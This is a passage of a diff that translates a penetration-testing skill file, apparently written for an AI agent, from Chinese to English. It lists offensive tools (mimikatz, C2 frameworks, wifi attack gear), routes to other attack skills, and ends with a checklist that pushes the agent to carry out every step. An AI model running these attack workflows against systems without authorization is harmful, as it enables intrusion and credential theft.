 `winPEAS` `linpeas` `GodPotato` `PrintSpoofer` `watson`
 
-### 横向移动
+### Lateral movement
 `mimikatz` `crackmapexec/netexec` `impacket` `bloodhound` `certipy` `coercer` `responder` `evil-winrm`
 
-### C2 框架
+### C2 frameworks
 `cobalt-strike` `sliver` `havoc` `mythic` `adaptixc2`
 
-### 近源渗透
+### Close-access penetration
 `fluxion` `aircrack-ng` `proxmark3` `rubber-ducky` `wifi-pineapple`
 
 ---
 
-## 与本包其他 Skill 的关系
+## Relationship to the other skills in this package
 
-| 需求 | 路由到 |
-|------|--------|
-| Web 漏洞深度利用 | `pentest-tools/SKILL.md` |
-| 内网 AD 攻击详细步骤 | `windows-ad/SKILL.md` |
-| 逆向分析恶意样本 | `reverse-engineering/SKILL.md` |
-| APK 逆向（移动端渗透） | `apk-reverse/SKILL.md` |
-| JS 前端签名绕过 | `js-reverse/SKILL.md` |
-| 自动化群体渗透 | Pentest Swarm AI（`pentestswarm scan --swarm`） |
-| AI 辅助渗透 | `mcp-kali-server` / `metasploitmcp` / `hexstrike-ai` |
-| 报告生成 | `docs-generator/SKILL.md` |
-| 攻击路径图 | `diagram-generator/SKILL.md` |
+| Need | Route to |
+|------|----------|
+| Deep web-vulnerability exploitation | `pentest-tools/SKILL.md` |
+| Detailed internal AD attack steps | `windows-ad/SKILL.md` |
+| Reverse-analyze a malicious sample | `reverse-engineering/SKILL.md` |
+| APK reverse engineering (mobile penetration) | `apk-reverse/SKILL.md` |
+| JS frontend signature bypass | `js-reverse/SKILL.md` |
+| Automated swarm penetration | Pentest Swarm AI (`pentestswarm scan --swarm`) |
+| AI-assisted penetration | `mcp-kali-server` / `metasploitmcp` / `hexstrike-ai` |
+| Report generation | `docs-generator/SKILL.md` |
+| Attack-path diagram | `diagram-generator/SKILL.md` |
 
+## Task-completion self-check (MUST pass before claiming completion)
 
-## 任务完成自检（声称完成前 MUST 通过）
-
-- [ ] 我是否执行了工作流中的每一步（而不是只阅读）？
-- [ ] 我是否基于 `tool-index` 使用了真实工具路径？
-- [ ] 我是否产出了可复现证据（命令/脚本/截图/报告）？
-- [ ] 我是否完成并回写了 RULES 要求的 Checklist 项？
+- [ ] Did I execute every workflow step (rather than only reading them)?
+- [ ] Did I use real tool paths from `tool-index`?
+- [ ] Did I produce reproducible evidence (commands/scripts/screenshots/report)?
+- [ ] Did I complete and write back the checklist items RULES requires?
